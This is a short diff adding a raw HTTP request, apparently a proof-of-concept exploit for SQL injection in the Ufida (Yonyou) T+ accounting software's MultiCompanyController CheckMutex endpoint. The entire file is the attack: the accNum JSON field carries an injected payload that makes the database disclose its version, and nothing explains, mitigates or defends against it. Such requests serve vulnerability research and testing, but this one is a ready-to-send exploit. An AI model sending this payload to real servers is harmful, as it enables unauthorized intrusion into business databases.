@@ -1,0 +1,10 @@
+POST /tplus/ajaxpro/Ufida.T.SM.UIP.MultiCompanyController,Ufida.T.SM.UIP.ashx?method=CheckMutex HTTP/1.1
+Host: IP
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/114.0.0.0 Safari/537.36
+Accept: text/css,*/*;q=0.1
+Accept-Encoding: gzip, deflate
+Accept-Language: zh-CN,zh;q=0.9
+Connection: close
+Content-Length: 79
+
+{"accNum": "3'and (select @@version)>0--", "functionTag": "SYS0104", "url": ""}
